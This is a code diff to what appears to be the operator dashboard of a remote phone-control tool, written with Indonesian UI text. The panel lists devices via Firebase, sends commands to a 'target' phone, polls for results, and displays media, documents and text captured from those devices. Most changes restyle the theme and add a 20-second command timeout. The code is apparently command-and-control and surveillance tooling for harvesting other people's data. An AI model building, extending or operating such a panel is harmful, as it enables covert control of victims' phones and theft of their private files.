       labelEl.textContent = f.label + (f.required ? ' *' : '');
       div.appendChild(labelEl);
 
@@ -1381,10 +1512,10 @@ function openCommandModal(cmd) {
         const btn = document.createElement('button');
         btn.type = 'button';
         btn.id = 'field-' + f.key;
-        btn.className = 'w-full bg-white/5 border border-white/10 rounded-xl px-3 py-2.5 text-sm text-left text-white flex items-center justify-between';
+        btn.className = 'w-full bg-white border-2 border-[#C9A0A6] rounded-xl px-3 py-2.5 text-sm text-left text-[#1A0A0E] font-bold flex items-center justify-between';
         btn.dataset.value = f.default || '';
         const curLabel = f.options.find(o => o.v === (f.default || ''))?.l || 'Pilih...';
-        btn.innerHTML = `<span class="option-label">${curLabel}</span><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round" class="text-[#9B737C]"><polyline points="6 9 12 15 18 9"/></svg>`;
+        btn.innerHTML = `<span class="option-label">${curLabel}</span><svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.4" stroke-linecap="round" stroke-linejoin="round" class="text-[#8B1E2D]"><polyline points="6 9 12 15 18 9"/></svg>`;
         btn.onclick = () => openPicker(f, btn);
         btn.addEventListener('pickerchange', () => applyFieldDependencies(cmd));
         div.appendChild(btn);
@@ -1393,7 +1524,7 @@ function openCommandModal(cmd) {
         ta.id = 'field-' + f.key;
         ta.rows = 5;
         if (f.placeholder) ta.placeholder = f.placeholder;
-        ta.className = 'w-full bg-white/5 border border-white/10 rounded-xl px-3 py-2.5 text-xs text-white font-mono resize-none';
+        ta.className = 'w-full bg-white border-2 border-[#C9A0A6] rounded-xl px-3 py-2.5 text-xs text-[#1A0A0E] font-mono resize-none';
         div.appendChild(ta);
       } else {
         const inp = document.createElement('input');
@@ -1403,7 +1534,7 @@ function openCommandModal(cmd) {
         if (f.min != null) inp.min = f.min;
         if (f.max != null) inp.max = f.max;
         if (f.default != null) inp.value = f.default;
-        inp.className = 'w-full bg-white/5 border border-white/10 rounded-xl px-3 py-2.5 text-sm text-white';
+        inp.className = 'w-full bg-white border-2 border-[#C9A0A6] rounded-xl px-3 py-2.5 text-sm text-[#1A0A0E] font-bold';
         div.appendChild(inp);
       }
       fields.appendChild(div);
@@ -1454,6 +1585,11 @@ function openPicker(field, targetBtn) {
 
 async function sendModalCommand() {
   if (!activeModal || !currentDeviceId) return;
+  if (activeModal.customCallback) {
+    try { activeModal.customCallback(); } catch (e) { toast('Err: ' + e.message, 'red'); }
+    closeModal();
+    return;
+  }
   if (isSending) { toast('Masih mengirim...', 'orange'); return; }
   const now = Date.now();
   if (now - lastSendTs < SEND_COOLDOWN_MS) {
@@ -1538,7 +1674,7 @@ async function loadActivityTab(isBackground = false) {
     if (!currentDeviceId) {
       const first = devices[0]?.id;
       if (!first) {
-        document.getElementById('activity-list').innerHTML = '<div class="text-center text-xs text-[#7A5A61] py-8">Belum ada device terhubung</div>';
+        document.getElementById('activity-list').innerHTML = '<div class="text-center text-xs text-[#8B1E2D] py-8">Belum ada device terhubung</div>';
         if (!isBackground) hideRefreshOverlay();
         return;
       }
@@ -1550,7 +1686,7 @@ async function loadActivityTab(isBackground = false) {
     ]);
     const list = document.getElementById('activity-list');
     if (!actData) {
-      list.innerHTML = '<div class="text-center text-xs text-[#7A5A61] py-8">Belum ada aktivitas terekam</div>';
+      list.innerHTML = '<div class="text-center text-xs text-[#8B1E2D] py-8">Belum ada aktivitas terekam</div>';
       if (!isBackground) hideRefreshOverlay();
       return;
     }
@@ -1559,19 +1695,19 @@ async function loadActivityTab(isBackground = false) {
     list.innerHTML = '';
     items.slice(0, 100).forEach(it => {
       const el = document.createElement('div');
-      el.className = 'surface rounded-2xl p-3 fade-in';
+      el.className = 'surface p-3 fade-in';
       const t = new Date(it.ts || Date.now()).toLocaleString('id-ID', { hour12: false });
 
       if (it.item_type === 'media' && it.media_id && mediaData && mediaData[it.media_id]) {
         const m = mediaData[it.media_id];
         el.innerHTML = `
           <div class="flex items-center justify-between mb-2">
-            <span class="text-xs font-semibold text-white">${escapeHtml(it.type || 'media')}</span>
-            <span class="text-[10px] text-[#7A5A61] font-mono">${t}</span>
+            <span class="text-xs font-bold text-[#1A0A0E]">${escapeHtml(it.type || 'media')}</span>
+            <span class="text-[10px] text-[#8B1E2D] font-mono font-bold">${t}</span>
           </div>
-          <div id="media-thumb-${it.id}" class="rounded-xl overflow-hidden bg-black/40 cursor-pointer"></div>
+          <div id="media-thumb-${it.id}" class="rounded-xl overflow-hidden bg-[#F4E4E6] cursor-pointer"></div>
           <div class="flex items-center justify-between mt-2">
-            <span class="text-[11px] text-[#9B737C] truncate flex-1">${escapeHtml(it.label || '')}</span>
+            <span class="text-[11px] text-[#8B1E2D] truncate flex-1 font-bold">${escapeHtml(it.label || '')}</span>
             <button class="copy-btn ml-2" onclick="event.stopPropagation(); openMediaInViewer('${it.id}')">Buka File</button>
           </div>
         `;
@@ -1590,7 +1726,7 @@ async function loadActivityTab(isBackground = false) {
           thumb.appendChild(img);
           thumb.onclick = () => openMediaViewer(img.src, m.mime || 'image/jpeg');
         } else {
-          thumb.innerHTML = '<div class="w-full h-16 flex items-center justify-center text-[10px] text-[#9B737C]">' + escapeHtml(it.label || 'document') + '</div>';
+          thumb.innerHTML = '<div class="w-full h-16 flex items-center justify-center text-[10px] text-[#8B1E2D] font-bold">' + escapeHtml(it.label || 'document') + '</div>';
           thumb.onclick = () => openDocumentInViewer(m);
         }
         window['__media_' + it.id] = m;
@@ -1606,14 +1742,14 @@ async function loadActivityTab(isBackground = false) {
         const bigFile = content.startsWith('File terlalu besar');
         el.innerHTML = `
           <div class="flex items-center justify-between mb-2">
-            <span class="text-xs font-semibold text-white">${escapeHtml(it.type || 'document')}</span>
-            <span class="text-[10px] text-[#7A5A61] font-mono">${t}</span>
+            <span class="text-xs font-bold text-[#1A0A0E]">${escapeHtml(it.type || 'document')}</span>
+            <span class="text-[10px] text-[#8B1E2D] font-mono font-bold">${t}</span>
           </div>
           <div class="flex items-center gap-2 mb-2">
-            <span class="text-[11px] text-[#D9BFC4] truncate flex-1">File: ${escapeHtml(label)}</span>
-            <span class="text-[9px] px-1.5 py-0.5 rounded bg-[#D62839]/20 text-[#E6394A] uppercase">${ext}</span>
+            <span class="text-[11px] text-[#3A0F16] truncate flex-1 font-bold">File: ${escapeHtml(label)}</span>
+            <span class="text-[9px] px-1.5 py-0.5 rounded bg-[#F4E4E6] text-[#8B1E2D] uppercase font-bold">${ext}</span>
           </div>
-          ${bigFile ? `<div class="text-[11px] text-[#C9AFB4] mb-2">${escapeHtml(content)}</div>` : ''}
+          ${bigFile ? `<div class="text-[11px] text-[#8B1E2D] mb-2 font-bold">${escapeHtml(content)}</div>` : ''}
           <div class="flex gap-2">
             ${!bigFile ? `<button class="copy-btn flex-1" onclick="event.stopPropagation(); openDocActivity('${it.id}')">Buka File</button>` : ''}
             <button class="copy-btn flex-1" onclick="event.stopPropagation(); openTextActivity('${it.id}')">Lihat Penuh</button>
@@ -1630,10 +1766,10 @@ async function loadActivityTab(isBackground = false) {
       const isLong = content.length > 200 || content.includes('\n');
       el.innerHTML = `
         <div class="flex items-center justify-between mb-1">
-          <span class="text-xs font-semibold text-white">${escapeHtml(it.type || 'event')}</span>
-          <span class="text-[10px] text-[#7A5A61] font-mono">${t}</span>
+          <span class="text-xs font-bold text-[#1A0A0E]">${escapeHtml(it.type || 'event')}</span>
+          <span class="text-[10px] text-[#8B1E2D] font-mono font-bold">${t}</span>
         </div>
-        <div class="text-[11px] text-[#D9BFC4] whitespace-pre-wrap break-words max-h-40 overflow-hidden relative">
+        <div class="text-[11px] text-[#3A0F16] whitespace-pre-wrap break-words max-h-40 overflow-hidden relative font-bold">
           ${escapeHtml(isLong ? content.slice(0, 200) + '...' : content)}
         </div>
         ${isLong ? `<button class="copy-btn mt-2" onclick="event.stopPropagation(); openTextActivity('${it.id}')">Lihat Penuh</button>` : ''}
@@ -1641,20 +1777,22 @@ async function loadActivityTab(isBackground = false) {
       window['__act_' + it.id] = { type: it.type || 'event', content, ts: it.ts || Date.now() };
       list.appendChild(el);
     });
-    if (items.length === 0) list.innerHTML = '<div class="text-center text-xs text-[#7A5A61] py-8">Belum ada aktivitas terekam</div>';
+    if (items.length === 0) list.innerHTML = '<div class="text-center text-xs text-[#8B1E2D] py-8">Belum ada aktivitas terekam</div>';
     if (!isBackground) hideRefreshOverlay();
   } catch (e) {
-    document.getElementById('activity-list').innerHTML = '<div class="text-center text-xs text-[#E6394A] py-8">Gagal load: ' + escapeHtml(e.message) + '</div>';
+    document.getElementById('activity-list').innerHTML = '<div class="text-center text-xs text-[#A0202E] py-8 font-bold">Gagal load: ' + escapeHtml(e.message) + '</div>';
     if (!isBackground) hideRefreshOverlay();
   }
 }
 
 function openResponsePanel(cmdId, title, subtitle) {
   activeRespCmdId = cmdId;
+  activeRespDeadline = Date.now() + CMD_TIMEOUT_MS;
   document.getElementById('resp-title').textContent = title || 'Response';
   document.getElementById('resp-subtitle').textContent = subtitle || cmdId;
-  document.getElementById('resp-body').innerHTML = '<div class="text-center text-xs text-[#7A5A61] py-8">Menunggu respon...</div>';
+  document.getElementById('resp-body').innerHTML = '<div class="text-center text-xs text-[#8B1E2D] py-8 font-bold">Menunggu respon...</div>';
   document.getElementById('resp-progress').classList.remove('hidden');
+  document.getElementById('resp-timer').textContent = 'Timeout 20s';
   document.getElementById('response-panel').classList.remove('hidden');
   startRespPolling();
 }
@@ -1665,31 +1803,28 @@ function closeResponsePanel() {
 }
 async function pollResponse() {
   if (!activeRespCmdId || !currentDeviceId) return;
+  const remaining = Math.ceil((activeRespDeadline - Date.now()) / 1000);
+  if (remaining <= 0) {
+    document.getElementById('resp-body').innerHTML = `<div class="text-center text-xs text-[#A0202E] py-8 font-bold">Timeout 20 detik — device tidak respon.<br>Cek koneksi HP target atau kirim ulang.</div>`;
+    document.getElementById('resp-progress').classList.add('hidden');
+    return;
+  }
+  document.getElementById('resp-timer').textContent = 'Timeout ' + remaining + 's';
   try {
     const data = await fbGet('devices/' + currentDeviceId);
     if (!data) return;
     const cmd = data.commands?.[activeRespCmdId];
     const res = data.results?.[activeRespCmdId];
-    if (cmd) {
-      const status = cmd.status;
-      if (status === 'done' || status === 'failed') {
-        document.getElementById('resp-progress').classList.add('hidden');
-        if (status === 'failed' && !res) {
-          document.getElementById('resp-body').innerHTML = `<div class="text-center text-xs text-[#E6394A] py-8">Command gagal dieksekusi</div>`;
-          return;
-        }
-      }
-    }
     if (res) {
-      document.getElementById('resp-body').innerHTML = `<pre class="bg-[#0E0507] p-3 rounded-xl text-xs text-[#E8D4D8] whitespace-pre-wrap break-words selectable">${escapeHtml(res.output || '(no output)')}</pre>`;
+      document.getElementById('resp-body').innerHTML = `<pre class="bg-white p-3 rounded-xl text-xs text-[#1A0A0E] whitespace-pre-wrap break-words selectable font-bold">${escapeHtml(res.output || '(no output)')}</pre>`;
       document.getElementById('resp-progress').classList.add('hidden');
       return;
     }
-    if (cmd && cmd.status === 'done') {
-      document.getElementById('resp-body').innerHTML = `<pre class="bg-[#0E0507] p-3 rounded-xl text-xs text-[#E8D4D8] whitespace-pre-wrap break-words selectable">Command dieksekusi, menunggu result...</pre>`;
+    if (cmd && (cmd.status === 'done' || cmd.status === 'failed')) {
+      document.getElementById('resp-body').innerHTML = `<pre class="bg-white p-3 rounded-xl text-xs text-[#1A0A0E] whitespace-pre-wrap break-words selectable font-bold">Command ${cmd.status === 'done' ? 'dieksekusi' : 'gagal'} — menunggu result...</pre>`;
     }
   } catch (e) {}
-  activeRespTimer = setTimeout(pollResponse, 800);
+  activeRespTimer = setTimeout(pollResponse, 500);
 }
 function startRespPolling() { pollResponse(); }
 
@@ -1697,13 +1832,13 @@ async function testConn() {
   const badge = document.getElementById('conn-fb-badge');
   const pingEl = document.getElementById('conn-ping');
   badge.textContent = 'MENGUJI';
-  badge.className = 'px-2 py-0.5 rounded-full text-[10px] badge-offline';
+  badge.className = 'px-2 py-0.5 rounded-full text-[10px] badge-offline font-bold';
   const t0 = performance.now();
   try {
     await fbGet('devices');
     const dt = Math.round(performance.now() - t0);
     badge.textContent = 'TERHUBUNG';
-    badge.className = 'px-2 py-0.5 rounded-full text-[10px] badge-online';
+    badge.className = 'px-2 py-0.5 rounded-full text-[10px] badge-online font-bold';
     pingEl.textContent = dt + ' ms';
     const data = await fbGet('devices');
     const list = data ? Object.entries(data) : [];
@@ -1712,20 +1847,20 @@ async function testConn() {
     const connList = document.getElementById('conn-list');
     connList.innerHTML = '';
     if (list.length === 0) {
-      connList.innerHTML = '<div class="text-center text-[#7A5A61] py-3">Belum ada data</div>';
+      connList.innerHTML = '<div class="text-center text-[#8B1E2D] py-3 font-bold">Belum ada data</div>';
     } else {
       list.forEach(([id, d]) => {
         const last = d.info?.last_seen || 0;
         const isOn = now - last < 60000;
         if (isOn) on++; else off++;
         const row = document.createElement('div');
-        row.className = 'flex items-center justify-between py-2 border-b border-white/5 last:border-0';
+        row.className = 'flex items-center justify-between py-2 border-b border-[#8B1E2D]/15 last:border-0';
         row.innerHTML = `
           <div class="min-w-0">
-            <div class="text-white text-xs truncate">${escapeHtml(d.info?.model || id)}</div>
-            <div class="text-[10px] text-[#7A5A61] font-mono">${id}</div>
+            <div class="text-[#1A0A0E] text-xs truncate font-bold">${escapeHtml(d.info?.model || id)}</div>
+            <div class="text-[10px] text-[#8B1E2D] font-mono font-bold">${id}</div>
           </div>
-          <span class="px-2 py-0.5 rounded-full text-[10px] ${isOn ? 'badge-online' : 'badge-offline'}">${isOn ? 'Online' : 'Offline'}</span>
+          <span class="px-2 py-0.5 rounded-full text-[10px] font-bold ${isOn ? 'badge-online' : 'badge-offline'}">${isOn ? 'Online' : 'Offline'}</span>
         `;
         connList.appendChild(row);
       });
@@ -1735,7 +1870,7 @@ async function testConn() {
     document.getElementById('conn-offline').textContent = off;
   } catch (e) {
     badge.textContent = 'GAGAL';
-    badge.className = 'px-2 py-0.5 rounded-full text-[10px] badge-offline';
+    badge.className = 'px-2 py-0.5 rounded-full text-[10px] badge-offline font-bold';
     pingEl.textContent = 'ERR';
     toast('Koneksi gagal: ' + e.message, 'red');
   }
@@ -1797,17 +1932,6 @@ function updateClock() {
   if (el) el.textContent = hh + ':' + mm + ':' + ss;
 }
 setInterval(updateClock, 1000);
-
-// Hide splash after 2.5s or when video ends
-function hideSplash() {
-  const sp = document.getElementById('splash');
-  if (sp && !sp.classList.contains('hide')) {
-    sp.classList.add('hide');
-    setTimeout(() => sp.style.display = 'none', 700);
-  }
-}
-document.getElementById('splash-video').addEventListener('error', hideSplash);
-setTimeout(hideSplash, 3500);
 
 (async () => {
   try {
